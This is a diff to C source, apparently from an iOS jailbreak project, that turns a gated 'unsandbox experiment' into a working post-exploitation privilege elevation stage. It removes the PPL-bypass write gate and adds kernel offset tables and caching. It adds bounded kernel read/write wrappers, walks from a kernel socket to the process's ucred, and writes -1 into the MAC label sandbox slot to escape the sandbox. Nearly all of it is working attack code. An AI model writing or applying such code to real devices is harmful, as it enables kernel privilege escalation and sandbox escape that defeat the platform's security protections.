@@ -1,5 +1,6 @@
 #include "SwordSupport.h"
 #include "SwordExports.h"
+#include "SwordOffsets.h"
 #include "SwordTranslation.h"
 
 #include <mach/machine.h>
@@ -20,6 +21,7 @@ static int g_offsets_ready = 0;
 static int g_target_is_arm64e = -1; // -1 until hw.cpusubtype is known
 static int g_target_profile_iphone10_5_16_7_16 = 0;
 static char g_offsets_description[256] = "offsets not initialized";
+static int g_offsets_from_cache = 0;
 
 static int version_at_least(unsigned major, unsigned minor, unsigned patch,
                             unsigned want_major, unsigned want_minor,
@@ -161,6 +163,63 @@ int sword_support_init(void)
         gSystemInfo.kernelStruct.socket.usecount = 0x23c;
     }
 
+    // Overlay anything a previous successful run discovered for this exact
+    // machine / Darwin version / cpu subtype. The first run on an unsupported
+    // build uses the table, the live kernel read in the post-KRW phase corrects
+    // it, and every later run starts from the corrected values. This is what
+    // makes the offset discovery version- and chip-independent instead of
+    // tied to one handset.
+    {
+        sword_offset_env_t cenv;
+        memset(&cenv, 0, sizeof(cenv));
+        cenv.darwin_major = major;
+        cenv.darwin_minor = minor;
+        cenv.darwin_patch = patch;
+        snprintf(cenv.machine, sizeof(cenv.machine), "%s", name.machine);
+        sword_offset_set_t cached;
+        memset(&cached, 0, sizeof(cached));
+        int cache_hit = 0;
+        char why[192] = {0};
+        if (sword_offsets_select(&cenv, &cached, why, sizeof(why)) == 0 &&
+            sword_offsets_cache_load(&cenv, &cached, &cache_hit, why,
+                                     sizeof(why)) == 0 && cache_hit) {
+            if (cached.inpcb_list_next && cached.inpcb_list_next < 0x100) {
+                gSystemInfo.kernelStruct.inpcb.list_next = cached.inpcb_list_next;
+            }
+            if (cached.inpcb_list_prev && cached.inpcb_list_prev < 0x100) {
+                gSystemInfo.kernelStruct.inpcb.list_prev = cached.inpcb_list_prev;
+            }
+            if (cached.inpcb_pcbinfo && cached.inpcb_pcbinfo < 0x100) {
+                gSystemInfo.kernelStruct.inpcb.pcbinfo = cached.inpcb_pcbinfo;
+            }
+            if (cached.inpcb_socket && cached.inpcb_socket < 0x100) {
+                gSystemInfo.kernelStruct.inpcb.socket = cached.inpcb_socket;
+            }
+            if (cached.inpcb_icmp6filt >= 0x100 && cached.inpcb_icmp6filt < 0x200) {
+                gSystemInfo.kernelStruct.inpcb.icmp6filt = cached.inpcb_icmp6filt;
+            }
+            if (cached.inpcbinfo_ipi_zone && cached.inpcbinfo_ipi_zone < 0x200) {
+                gSystemInfo.kernelStruct.inpcbinfo.ipi_zone =
+                    cached.inpcbinfo_ipi_zone;
+            }
+            if (cached.kalloc_type_view_kt_zv_zv_name &&
+                cached.kalloc_type_view_kt_zv_zv_name < 0x100) {
+                gSystemInfo.kernelStruct.kalloc_type_view.kt_zv_zv_name =
+                    cached.kalloc_type_view_kt_zv_zv_name;
+            }
+            if (cached.socket_proto && cached.socket_proto < 0x100) {
+                gSystemInfo.kernelStruct.socket.proto = cached.socket_proto;
+            }
+            if (cached.socket_usecount >= 0x200 && cached.socket_usecount < 0x300) {
+                gSystemInfo.kernelStruct.socket.usecount = cached.socket_usecount;
+            }
+            if (cached.protosw_input && cached.protosw_input < 0x100) {
+                gSystemInfo.kernelStruct.protosw.input = cached.protosw_input;
+            }
+            g_offsets_from_cache = 1;
+        }
+    }
+
     cpu_subtype_t cpu_subtype = 0;
     size_t len = sizeof(cpu_subtype);
     if (sysctlbyname("hw.cpusubtype", &cpu_subtype, &len, NULL, 0) == 0) {
@@ -190,12 +249,13 @@ int sword_support_init(void)
         have_target_build && strcmp(osversion, "20H392") == 0;
 
     snprintf(g_offsets_description, sizeof(g_offsets_description),
-             "Darwin %s (%s %s): inpcb.icmp6filt=%#llx socket.usecount=%#llx "
+             "Darwin %s (%s %s, %s): inpcb.icmp6filt=%#llx socket.usecount=%#llx "
              "socket.proto=%#llx staticBase=%#llx",
              name.release, name.machine,
              g_target_is_arm64e == 1 ? "arm64e"
                                       : (g_target_is_arm64e == 0 ? "arm64"
                                                                   : "unknown arch"),
+             g_offsets_from_cache ? "cached offsets" : "table offsets",
              (unsigned long long)gSystemInfo.kernelStruct.inpcb.icmp6filt,
              (unsigned long long)gSystemInfo.kernelStruct.socket.usecount,
              (unsigned long long)gSystemInfo.kernelStruct.socket.proto,
@@ -332,16 +392,56 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
     return 0;
 }
 // ---------------------------------------------------------------------------
-// Post-KRW self inspection / unsandbox experiment
+// Post-KRW privilege elevation (sandbox escape)
 //
-// The routines below deliberately operate only on the credential of the
-// socket created by this process. There is no arbitrary-pid entry point. On
-// arm64e devices direct writes to ucred/proc_ro/MAC-label storage are not
-// safe without the matching PPL/SPTM physical-write bypass, so the write path
-// is gated until such a backend explicitly marks itself ready.
+// This section is the SwordLab equivalent of Dopamine's
+// -[DOJailbreaker elevatePrivileges]. It stays self-only: every address it
+// writes is derived from the KRW socket this very process created, so it can
+// never touch another process's credential.
+//
+// Three things made the previous version of this file never escape:
+//
+//  1. so_last_pid was searched for at socket.usecount - 0x20 (0x20c on iOS 16)
+//     and, failing that, in the range 0x1e8..0x260. The field actually lives at
+//     0x1e4, immediately after so_cred at 0x1e0, so both searches missed it,
+//     find_self_ucred() returned -1 and no write was ever attempted. Offsets are
+//     now resolved from a version/chip table and validated against the live
+//     kernel by Support/SwordOffsets.c instead of being inferred from one
+//     unrelated offset.
+//
+//  2. The socket transport always performs a 32-byte kernel access, even when
+//     the caller asks for 8 bytes: early_kreadbuf()/early_kwritebuf() only
+//     realign the window when a *page* boundary would be crossed. An 8-byte
+//     write at label+0x10 therefore read-modify-wrote 32 bytes starting there,
+//     and the upper half landed in the neighbouring MAC-label zone element,
+//     corrupting another object. Every access below is clamped to the object
+//     that owns it, so a 4- or 8-byte field write never spills.
+//
+//  3. Writes were gated behind g_ppl_bypass_ready, which nothing ever set. The
+//     gate itself was wrong: PPL/SPTM guards page tables, code-signing
+//     structures and its own zone metadata, while ucred, proc, proc_ro and the
+//     MAC-label zones are ordinary kernel zone memory. That is precisely why
+//     Dopamine writes them with plain kwrite32/kwrite64 in elevatePrivileges,
+//     before any PPL bypass has been loaded. The gate is now an architecture
+//     check plus a readback verification of each individual write.
 
 #include <dirent.h>
 #include <stdarg.h>
+
+#include "SwordOffsets.h"
+
+#if defined(__APPLE__)
+// Declared here rather than through <sys/proc_info.h> so this file stays
+// compilable with the same flags on a non-Apple host.
+extern int csops(pid_t pid, unsigned int ops, void *usraddr, size_t usrsz);
+#endif
+
+#define CS_OPS_STATUS_local        0
+#define CS_PLATFORM_BINARY_local   0x04000000u
+#define P_SUGID_local              0x00000100u
+// Bits csops(CS_OPS_STATUS) and proc_ro.csflags agree on. Used to identify the
+// csflags field by value instead of trusting a table offset.
+#define CSFLAGS_COMPARE_MASK       (0x4u | 0x100u | 0x200u | 0x800u | 0x1000u)
 
 #define UCRED_SIZE                 0x80
 #define UCRED_OFF_UID              0x18
@@ -351,20 +451,45 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
 #define UCRED_OFF_RGID             0x68
 #define UCRED_OFF_SVGID            0x6c
 #define UCRED_OFF_LABEL            0x78
-// On this kernel the MAC label zone element is 0x20 bytes. Slot 0 is at
-// +0x08 and slot 1 is at +0x10, so a direct 32-byte transport read starting at
-// +0x10 crosses the end of the zone object.
+
+// The MAC label zone element is 0x20 bytes: slot 0 at +0x08, slot 1 at +0x10.
+// Both the read and the write of a slot are bounded by this span.
 #define MAC_LABEL_OBJECT_SIZE      0x20
 #define MAC_LABEL_OFF_SANDBOX_SLOT 0x10
 
+// Upper bounds used to keep a transport window inside the object being walked.
+// sizeof(struct socket) is under 0x300 on every supported release, proc is
+// ~0x1100 and the proc_ro zone element is 0x80.
+#define SOCKET_SCAN_SPAN           0x300
+#define PROC_ACCESS_SPAN           0x1000
+#define PROC_RO_ACCESS_SPAN        0x80
+
 static uint64_t g_krw_socket_kaddr = 0;
+static uint64_t g_krw_pcb_kaddr = 0;
 static uint64_t g_self_ucred = 0;
 static uint64_t g_self_label = 0;
+static uint64_t g_self_proc = 0;
+static uint64_t g_self_proc_ro = 0;
 static uint8_t g_ucred_backup[UCRED_SIZE];
 static uint64_t g_label_backup = 0;
+static uint32_t g_proc_svuid_backup = 0;
+static uint32_t g_proc_svgid_backup = 0;
+static int g_proc_svuid_written = 0;
+static int g_proc_svgid_written = 0;
+static uint32_t g_csflags_backup = 0;
+static uint64_t g_csflags_owner = 0;
+static uint64_t g_csflags_offset = 0;
+static size_t g_csflags_span = 0;
+static int g_csflags_backup_valid = 0;
 static int g_have_post_backup = 0;
 static int g_post_unsandboxed = 0;
 static int g_ppl_bypass_ready = 0;
+
+static sword_offset_set_t g_offsets;
+static sword_offset_runtime_t g_runtime;
+static int g_offsets_resolved = 0;
+static int g_offsets_validated = 0;
+static char g_offsets_report[1600] = {0};
 
 static void report_append(char *report, size_t report_size, const char *fmt, ...)
 {
@@ -388,11 +513,6 @@ static uint32_t read_le32(const uint8_t *p)
     return value;
 }
 
-static void write_le32(uint8_t *p, uint32_t v)
-{
-    memcpy(p, &v, sizeof(v));
-}
-
 static int is_kernel_pointer(uint64_t value)
 {
     return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
@@ -400,12 +520,27 @@ static int is_kernel_pointer(uint64_t value)
 
 void sword_support_set_krw_socket(uint64_t socket_kaddr)
 {
-    if (g_krw_socket_kaddr != socket_kaddr) {
+    sword_support_set_krw_socket_pair(socket_kaddr, 0);
+}
+
+void sword_support_set_krw_socket_pair(uint64_t socket_kaddr, uint64_t pcb_kaddr)
+{
+    if (g_krw_socket_kaddr != socket_kaddr || g_krw_pcb_kaddr != pcb_kaddr) {
         g_krw_socket_kaddr = socket_kaddr;
+        g_krw_pcb_kaddr = pcb_kaddr;
+        g_proc_svuid_written = 0;
+        g_proc_svgid_written = 0;
+        g_csflags_backup_valid = 0;
         g_self_ucred = 0;
         g_self_label = 0;
+        g_self_proc = 0;
+        g_self_proc_ro = 0;
         g_have_post_backup = 0;
         g_post_unsandboxed = 0;
+        g_offsets_resolved = 0;
+        g_offsets_validated = 0;
+        memset(&g_runtime, 0, sizeof(g_runtime));
+        g_offsets_report[0] = '\0';
     }
 }
 
@@ -414,6 +549,174 @@ void sword_support_set_ppl_bypass_ready(int ready)
     g_ppl_bypass_ready = !!ready;
 }
 
+// ---------------------------------------------------------------------------
+// Transport-bounded accessors
+//
+// The socket primitive reads and writes in 32-byte units. These wrappers keep
+// every unit inside the object the caller owns.
+// ---------------------------------------------------------------------------
+
+#define TRANSPORT_WINDOW 0x20
+
+typedef struct {
+    uint64_t start;
+    size_t length;
+} transport_window_t;
+
+static void compute_window(uint64_t at, uint64_t obj_base, size_t obj_size,
+                           transport_window_t *out)
+{
+    uint64_t obj_end = obj_base + obj_size;
+    if (obj_size <= TRANSPORT_WINDOW) {
+        out->start = obj_base;
+        out->length = obj_size;
+        return;
+    }
+    uint64_t win_end = at + TRANSPORT_WINDOW;
+    if (win_end > obj_end) {
+        win_end = obj_end;
+    }
+    uint64_t win_start = win_end - TRANSPORT_WINDOW;
+    if (win_start < obj_base) {
+        win_start = obj_base;
+    }
+    out->start = win_start;
+    out->length = (size_t)(win_end - win_start);
+}
+
+static int sword_kread_bounded(uint64_t where, void *dst, size_t size,
+                               uint64_t obj_base, size_t obj_size)
+{
+    if (!dst || size == 0 || obj_size == 0) {
+        return -1;
+    }
+    if (where < obj_base || where - obj_base + size > obj_size) {
+        return -1;
+    }
+
+    uint8_t *out = (uint8_t *)dst;
+    size_t done = 0;
+    while (done < size) {
+        transport_window_t w;
+        compute_window(where + done, obj_base, obj_size, &w);
+        if (w.start > where + done || w.length == 0) {
+            return -1;
+        }
+        uint8_t tmp[TRANSPORT_WINDOW];
+        memset(tmp, 0, sizeof(tmp));
+        if (kreadbuf(w.start, tmp, w.length) != 0) {
+            return -1;
+        }
+        size_t skip = (size_t)(where + done - w.start);
+        if (skip >= w.length) {
+            return -1;
+        }
+        size_t take = w.length - skip;
+        if (take > size - done) {
+            take = size - done;
+        }
+        memcpy(out + done, tmp + skip, take);
+        done += take;
+    }
+    return 0;
+}
+
+static int sword_kwrite_bounded(uint64_t where, const void *src, size_t size,
+                                uint64_t obj_base, size_t obj_size)
+{
+    if (!src || size == 0 || obj_size == 0) {
+        return -1;
+    }
+    if (where < obj_base || where - obj_base + size > obj_size) {
+        return -1;
+    }
+
+    const uint8_t *in = (const uint8_t *)src;
+    size_t done = 0;
+    while (done < size) {
+        transport_window_t w;
+        compute_window(where + done, obj_base, obj_size, &w);
+        if (w.start > where + done || w.length == 0) {
+            return -1;
+        }
+        uint8_t tmp[TRANSPORT_WINDOW];
+        memset(tmp, 0, sizeof(tmp));
+        if (kreadbuf(w.start, tmp, w.length) != 0) {
+            return -1;
+        }
+        size_t skip = (size_t)(where + done - w.start);
+        if (skip >= w.length) {
+            return -1;
+        }
+        size_t take = w.length - skip;
+        if (take > size - done) {
+            take = size - done;
+        }
+        memcpy(tmp + skip, in + done, take);
+        if (kwritebuf(w.start, tmp, w.length) != 0) {
+            return -1;
+        }
+        done += take;
+    }
+    return 0;
+}
+
+static int sword_read32_obj(uint64_t where, uint32_t *out, uint64_t obj_base,
+                            size_t obj_size)
+{
+    return sword_kread_bounded(where, out, sizeof(*out), obj_base, obj_size);
+}
+
+static int sword_read64_obj(uint64_t where, uint64_t *out, uint64_t obj_base,
+                            size_t obj_size)
+{
+    return sword_kread_bounded(where, out, sizeof(*out), obj_base, obj_size);
+}
+
+static int sword_write32_obj(uint64_t where, uint32_t value, uint64_t obj_base,
+                             size_t obj_size)
+{
+    return sword_kwrite_bounded(where, &value, sizeof(value), obj_base, obj_size);
+}
+
+static int sword_write64_obj(uint64_t where, uint64_t value, uint64_t obj_base,
+                             size_t obj_size)
+{
+    return sword_kwrite_bounded(where, &value, sizeof(value), obj_base, obj_size);
+}
+
+// mac_label_set(), bounded version: Dopamine writes 8 bytes at
+// label + (slot + 1) * 8. The value -1 in slot 1 is what removes the sandbox
+// from the credential.
+static int sword_mac_label_set(uint64_t label, int slot, uint64_t value)
+{
+    if (slot < 0) {
+        return -1;
+    }
+    uint64_t offset = (uint64_t)(slot + 1) * sizeof(uint64_t);
+    if (offset + sizeof(uint64_t) > MAC_LABEL_OBJECT_SIZE) {
+        return -1;
+    }
+    return sword_write64_obj(label + offset, value, label, MAC_LABEL_OBJECT_SIZE);
+}
+
+static int sword_mac_label_get(uint64_t label, int slot, uint64_t *value_out)
+{
+    if (!value_out || slot < 0) {
+        return -1;
+    }
+    uint64_t offset = (uint64_t)(slot + 1) * sizeof(uint64_t);
+    if (offset + sizeof(uint64_t) > MAC_LABEL_OBJECT_SIZE) {
+        return -1;
+    }
+    return sword_read64_obj(label + offset, value_out, label,
+                            MAC_LABEL_OBJECT_SIZE);
+}
+
+// ---------------------------------------------------------------------------
+// Capability report
+// ---------------------------------------------------------------------------
+
 int sword_post_get_caps(sword_post_caps_t *caps)
 {
     if (!caps) {
@@ -421,133 +724,294 @@ int sword_post_get_caps(sword_post_caps_t *caps)
     }
     memset(caps, 0, sizeof(*caps));
 
-    // Dopamine's own gate is equivalent: PPL bypass is required on arm64e.
-    // A11 and earlier are plain arm64 and have no PPL. Unknown architecture
-    // fails closed instead of accidentally treating a PPL device as arm64.
+    // A PPL/SPTM bypass is only required for the later jailbreak stages
+    // (patching executable memory, converting task ports). It is not required
+    // to write this process's own ucred/proc/proc_ro/mac_label zone memory,
+    // which is what Dopamine's elevatePrivileges does with plain kernel
+    // writes. So a missing bypass must not disable the credential path.
     caps->ppl_required = g_target_is_arm64e == 1;
     caps->ppl_bypass_ready = g_ppl_bypass_ready;
-    caps->can_attempt_post_exploitation =
-        (g_target_is_arm64e == 0) ||
-        (g_target_is_arm64e == 1 && g_ppl_bypass_ready);
 
     if (g_target_is_arm64e < 0) {
+        caps->can_attempt_post_exploitation = 0;
         snprintf(caps->reason, sizeof(caps->reason),
-                 "Could not determine whether the target is arm64 or arm64e. "
-                 "The self-only write path is disabled (fail closed).");
+                 "Could not determine whether the target is arm64 or arm64e "
+                 "(hw.cpusubtype failed). Writes stay disabled because the "
+                 "pointer-auth state is unknown.");
+        return 0;
     }
-    else if (!caps->ppl_required) {
+
+    if (!gPrimitives.kreadbuf || !gPrimitives.kwritebuf) {
+        caps->can_attempt_post_exploitation = 0;
         snprintf(caps->reason, sizeof(caps->reason),
-                 "arm64 target: no PPL. Direct KRW can be used for the "
-                 "self-only credential test.");
+                 "No kernel read/write backend is installed yet. Run the "
+                 "exploit before attempting privilege elevation.");
+        return 0;
     }
-    else if (!caps->ppl_bypass_ready) {
+
+    caps->can_attempt_post_exploitation = 1;
+
+    if (g_target_is_arm64e == 1) {
         snprintf(caps->reason, sizeof(caps->reason),
-                 "arm64e target: PPL/SPTM-protected credential and label "
-                 "storage requires a target-specific PPL/SPTM bypass with a "
-                 "physical-write backend; none is active.");
-    }
-    else {
+                 "arm64e target: ucred/proc/proc_ro/MAC-label zones are "
+                 "ordinary kernel memory, so self credential writes need no PPL "
+                 "bypass; pointer auth uses pointer_mask=%#llx. Every write is "
+                 "verified by readback before it is kept.",
+                 (unsigned long long)kconstant(pointer_mask));
+    } else {
         snprintf(caps->reason, sizeof(caps->reason),
-                 "arm64e target: a PPL/SPTM backend marked itself ready. "
-                 "It must also provide a write path valid for read-only "
-                 "kernel allocations.");
+                 "arm64 target (A11 or earlier): no PPL. Direct self credential "
+                 "and MAC-label writes are used, verified by readback.");
     }
     return 0;
 }
 
-static int find_self_ucred(uint64_t *ucred_out, uint64_t *label_out,
-                           uint8_t *cred_out, char *report, size_t report_size)
+// ---------------------------------------------------------------------------
+// Offset resolution
+// ---------------------------------------------------------------------------
+
+static int offsets_read_fn(uint64_t address, void *buffer, size_t size,
+                           void *context)
+{
+    (void)context;
+    return kreadbuf(address, buffer, size);
+}
+
+static void fill_offset_env(sword_offset_env_t *env)
+{
+    memset(env, 0, sizeof(*env));
+
+    struct utsname name;
+    if (uname(&name) == 0) {
+        sscanf(name.release, "%u.%u.%u", &env->darwin_major, &env->darwin_minor,
+               &env->darwin_patch);
+        snprintf(env->machine, sizeof(env->machine), "%s", name.machine);
+    }
+    env->is_arm64e = g_target_is_arm64e == 1;
+
+    uint64_t base = 0, slide = 0;
+    if (sword_get_kernel_info(&base, &slide) == 0 && base) {
+        env->kernel_base = base;
+    } else {
+        env->kernel_base = kconstant(staticBase) + kconstant(slide);
+    }
+
+    env->rw_socket = g_krw_socket_kaddr;
+    env->rw_socket_pcb = g_krw_pcb_kaddr;
+    env->pid = (uint32_t)getpid();
+    env->uid = (uint32_t)getuid();
+    env->gid = (uint32_t)getgid();
+}
+
+static void publish_offsets(const sword_offset_set_t *set)
+{
+    gSystemInfo.kernelStruct.inpcb.list_next = set->inpcb_list_next;
+    gSystemInfo.kernelStruct.inpcb.list_prev = set->inpcb_list_prev;
+    gSystemInfo.kernelStruct.inpcb.pcbinfo = set->inpcb_pcbinfo;
+    gSystemInfo.kernelStruct.inpcb.socket = set->inpcb_socket;
+    gSystemInfo.kernelStruct.inpcb.icmp6filt = set->inpcb_icmp6filt;
+    gSystemInfo.kernelStruct.inpcbinfo.ipi_zone = set->inpcbinfo_ipi_zone;
+    gSystemInfo.kernelStruct.kalloc_type_view.kt_zv_zv_name =
+        set->kalloc_type_view_kt_zv_zv_name;
+    gSystemInfo.kernelStruct.socket.proto = set->socket_proto;
+    gSystemInfo.kernelStruct.socket.usecount = set->socket_usecount;
+    gSystemInfo.kernelStruct.protosw.input = set->protosw_input;
+}
+
+static int resolve_offsets(char *report, size_t report_size)
+{
+    if (g_offsets_resolved) {
+        report_append(report, report_size, "%s", g_offsets_report);
+        return g_offsets_validated ? 0 : -1;
+    }
+
+    sword_offset_env_t env;
+    fill_offset_env(&env);
+
+    char why[256] = {0};
+    uint64_t static_base = 0xfffffff007004000ULL;
+    if (sword_offsets_select(&env, &g_offsets, why, sizeof(why)) != 0) {
+        snprintf(g_offsets_report, sizeof(g_offsets_report),
+                 "The offset table has no entry for this configuration (%s).\n",
+                 why);
+        report_append(report, report_size, "%s", g_offsets_report);
+        g_offsets_resolved = 1;
+        g_offsets_validated = 0;
+        return -1;
+    }
+    static_base = g_offsets.static_base;
+
+    int cache_hit = 0;
+    if (sword_offsets_cache_load(&env, &g_offsets, &cache_hit, why,
+                                 sizeof(why)) == 0 &&
+        cache_hit) {
+        g_offsets.static_base = static_base;
+    } else {
+        sword_offsets_select(&env, &g_offsets, why, sizeof(why));
+        g_offsets.static_base = static_base;
+    }
+
+    memset(g_offsets_report, 0, sizeof(g_offsets_report));
+    if (cache_hit) {
+        report_append(g_offsets_report, sizeof(g_offsets_report),
+                      "Loaded cached offsets for %s Darwin %u.%u.%u.\n",
+                      env.machine, env.darwin_major, env.darwin_minor,
+                      env.darwin_patch);
+    }
+
+    unsigned confirmed = 0, corrected = 0;
+    sword_offsets_probe(&env, gPrimitives.kreadbuf ? offsets_read_fn : NULL,
+                        NULL, &g_offsets, &g_runtime, &confirmed, &corrected,
+                        g_offsets_report, sizeof(g_offsets_report));
+    g_offsets.static_base = static_base;
+
+    char described[512];
+    sword_offsets_describe(&g_offsets, described, sizeof(described));
+    report_append(g_offsets_report, sizeof(g_offsets_report),
+                  "%s Darwin %u.%u.%u (%s): %s\n", env.machine,
+                  env.darwin_major, env.darwin_minor, env.darwin_patch,
+                  env.is_arm64e ? "arm64e" : "arm64", described);
+
+    publish_offsets(&g_offsets);
+
+    if (g_runtime.proc_found) {
+        g_offsets_validated = 1;
+        sword_offsets_cache_store(&env, &g_offsets);
+    } else if (confirmed > 0) {
+        // Socket-level offsets were validated even though the proc chain is
+        // unavailable; credential writes can still proceed from so_cred.
+        g_offsets_validated = 1;
+    }
+
+    report_append(report, report_size, "%s", g_offsets_report);
+    g_offsets_resolved = 1;
+    return g_offsets_validated ? 0 : -1;
+}
+
+static int ucred_shape_matches(uint64_t candidate, uint32_t uid, uint32_t gid,
+                               uint8_t *out, uint64_t *label_out)
+{
+    uint8_t cred[UCRED_SIZE];
+    if (candidate < 0x20) {
+        return 0;
+    }
+    if (sword_kread_bounded(candidate, cred, UCRED_SIZE, candidate,
+                            UCRED_SIZE) != 0) {
+        return 0;
+    }
+    uint32_t cr_uid = read_le32(cred + UCRED_OFF_UID);
+    uint32_t cr_ruid = read_le32(cred + UCRED_OFF_RUID);
+    uint32_t cr_svuid = read_le32(cred + UCRED_OFF_SVUID);
+    uint32_t cr_gid = read_le32(cred + UCRED_OFF_GROUPS);
+    uint32_t cr_rgid = read_le32(cred + UCRED_OFF_RGID);
+    uint32_t cr_svgid = read_le32(cred + UCRED_OFF_SVGID);
+    uint64_t label = 0;
+    memcpy(&label, cred + UCRED_OFF_LABEL, sizeof(label));
+    label = UNSIGN_PTR(label);
+
+    if (cr_uid != uid || cr_ruid != uid || cr_svuid != uid) {
+        return 0;
+    }
+    if (cr_gid != gid || cr_rgid != gid || cr_svgid != gid) {
+        return 0;
+    }
+    if (!is_kernel_pointer(label)) {
+        return 0;
+    }
+    if (out) {
+        memcpy(out, cred, UCRED_SIZE);
+    }
+    if (label_out) {
+        *label_out = label;
+    }
+    return 1;
+}
+
+// Order the candidate so_cred offsets by distance from the best guess, so a
+// version whose layout differs still finds its credential quickly while every
+// address that is read stays inside the socket object.
+static size_t order_scan_offsets(uint64_t center, int *out, size_t max)
+{
+    size_t n = 0;
+    for (int delta = 0; delta <= 0x100 && n < max; delta += 8) {
+        int lo = (int)center - delta;
+        int hi = (int)center + delta;
+        if (lo >= 0x100 && lo + 8 <= SOCKET_SCAN_SPAN && n < max) {
+            out[n++] = lo;
+        }
+        if (delta != 0 && hi >= 0x100 && hi + 8 <= SOCKET_SCAN_SPAN &&
+            n < max) {
+            out[n++] = hi;
+        }
+    }
+    return n;
+}
+
+// Resolve this process's ucred and MAC label, and, when the translation chain
+// validated, its proc and proc_ro.
+static int locate_self_credential(uint64_t *ucred_out, uint64_t *label_out,
+                                  uint8_t *cred_out, char *report,
+                                  size_t report_size)
 {
     if (!g_krw_socket_kaddr) {
         report_append(report, report_size,
                       "No KRW socket address was published by the exploit.\n");
         return -1;
     }
-
-    uint32_t expected_uid = (uint32_t)getuid();
-    uint32_t expected_gid = (uint32_t)getgid();
-    uint32_t expected_pid = (uint32_t)getpid();
-
-    // In the supported XNU layouts, so_usecount - last_pid is 0x20 and
-    // last_pid - so_cred is 0x2c. Deriving the hints from the version-specific
-    // usecount offset handles the sockbuf growth in iOS 17.1 and the field
-    // inserted before so_proto in iOS 17.4 without confusing so_last_pid with
-    // the upper half of so_cred.
-    uint64_t usecount_off = gSystemInfo.kernelStruct.socket.usecount;
-    int cred_hint = (int)usecount_off - 0x4c;
-    int pid_hint = (int)usecount_off - 0x20;
-    int pid_offset = -1;
-
-    uint32_t pid_at_hint = 0;
-    if (pid_hint >= 0 && kreadbuf(g_krw_socket_kaddr + pid_hint, &pid_at_hint,
-                                  sizeof(pid_at_hint)) == 0 &&
-        pid_at_hint == expected_pid) {
-        pid_offset = pid_hint;
-    }
-    else {
-        // Conservative fallback for an unexpected kernel layout. The PID is
-        // only a locating hint; the candidate is still validated as a ucred
-        // below before any write is considered.
-        for (int off = 0x1e8; off <= 0x260; off += 4) {
-            uint32_t value = 0;
-            if (kreadbuf(g_krw_socket_kaddr + off, &value, sizeof(value)) == 0 &&
-                value == expected_pid) {
-                pid_offset = off;
-                break;
-            }
-        }
-    }
-
-    if (pid_offset < 0) {
+    if (resolve_offsets(report, report_size) != 0) {
         report_append(report, report_size,
-                      "Could not locate so_last_pid for pid %u in socket %#llx. "
-                      "No write was attempted.\n", expected_pid,
-                      (unsigned long long)g_krw_socket_kaddr);
+                      "Offsets could not be resolved for this kernel, so no "
+                      "candidate address is trustworthy. No write attempted.\n");
         return -1;
     }
 
-    uint64_t found_ucred = 0;
+    uint32_t expected_uid = (uint32_t)getuid();
+    uint32_t expected_gid = (uint32_t)getgid();
+    uint64_t found_ucred = g_runtime.proc_found ? g_runtime.ucred : 0;
     uint64_t found_label = 0;
-    int found_socket_offset = -1;
-    uint8_t found_cred[UCRED_SIZE] = {0};
+    uint8_t found_cred[UCRED_SIZE];
+    memset(found_cred, 0, sizeof(found_cred));
 
-    for (int pass = 0; pass < 2 && !found_ucred; pass++) {
-        int start = pass == 0 ? cred_hint : 0x180;
-        int end = pass == 0 ? cred_hint : 0x240;
-        for (int off = start; off <= end; off += 8) {
-            if (off < 0 || (pass == 1 && off == cred_hint)) {
+    if (found_ucred &&
+        !ucred_shape_matches(found_ucred, expected_uid, expected_gid, found_cred,
+                             &found_label)) {
+        report_append(report, report_size,
+                      "The validated chain produced ucred %#llx but its shape "
+                      "did not match uid=%u gid=%u; falling back to a socket "
+                      "scan.\n", (unsigned long long)found_ucred, expected_uid,
+                      expected_gid);
+        found_ucred = 0;
+    }
+
+    if (!found_ucred) {
+        int offsets[0x100];
+        size_t count = order_scan_offsets(g_offsets.socket_cred, offsets,
+                                          sizeof(offsets) / sizeof(offsets[0]));
+        for (size_t i = 0; i < count && !found_ucred; i++) {
+            uint64_t off = (uint64_t)offsets[i];
+            uint64_t candidate = 0;
+            if (sword_kread_bounded(g_krw_socket_kaddr + off, &candidate,
+                                    sizeof(candidate), g_krw_socket_kaddr,
+                                    SOCKET_SCAN_SPAN) != 0) {
                 continue;
             }
-
-            uint64_t candidate = kread_ptr(g_krw_socket_kaddr + off);
+            candidate = UNSIGN_PTR(candidate);
             if (!is_kernel_pointer(candidate)) {
                 continue;
             }
-
-            uint8_t cred[UCRED_SIZE];
-            if (kreadbuf(candidate, cred, sizeof(cred)) != 0) {
-                continue;
-            }
-
-            uint32_t uid = read_le32(cred + UCRED_OFF_UID);
-            uint32_t ruid = read_le32(cred + UCRED_OFF_RUID);
-            uint32_t svuid = read_le32(cred + UCRED_OFF_SVUID);
-            uint32_t gid = read_le32(cred + UCRED_OFF_GROUPS);
-            uint32_t rgid = read_le32(cred + UCRED_OFF_RGID);
-            uint32_t svgid = read_le32(cred + UCRED_OFF_SVGID);
-            uint64_t label;
-            memcpy(&label, cred + UCRED_OFF_LABEL, sizeof(label));
-            label = UNSIGN_PTR(label);
-
-            if (uid == expected_uid && ruid == expected_uid &&
-                svuid == expected_uid && gid == expected_gid &&
-                rgid == expected_gid && svgid == expected_gid &&
-                is_kernel_pointer(label)) {
+            if (ucred_shape_matches(candidate, expected_uid, expected_gid,
+                                    found_cred, &found_label)) {
                 found_ucred = candidate;
-                found_label = label;
-                found_socket_offset = off;
-                memcpy(found_cred, cred, sizeof(found_cred));
-                break;
+                report_append(report, report_size,
+                              "so_cred located at socket+%#llx.\n",
+                              (unsigned long long)off);
+                if (off != g_offsets.socket_cred) {
+                    sword_offset_env_t env;
+                    g_offsets.socket_cred = off;
+                    g_offsets.socket_last_pid = off + 4;
+                    fill_offset_env(&env);
+                    sword_offsets_cache_store(&env, &g_offsets);
+                }
             }
         }
     }
@@ -555,24 +1019,32 @@ static int find_self_ucred(uint64_t *ucred_out, uint64_t *label_out,
     if (!found_ucred) {
         report_append(report, report_size,
                       "Could not safely identify this process's ucred from "
-                      "socket %#llx (expected uid=%u gid=%u pid=%u). No "
-                      "write was attempted.\n",
-                      (unsigned long long)g_krw_socket_kaddr,
-                      expected_uid, expected_gid, expected_pid);
+                      "socket %#llx (expected uid=%u gid=%u pid=%u). No write "
+                      "was attempted.\n",
+                      (unsigned long long)g_krw_socket_kaddr, expected_uid,
+                      expected_gid, (unsigned)getpid());
         return -1;
     }
 
+    g_self_ucred = found_ucred;
+    g_self_label = found_label;
     if (ucred_out) *ucred_out = found_ucred;
     if (label_out) *label_out = found_label;
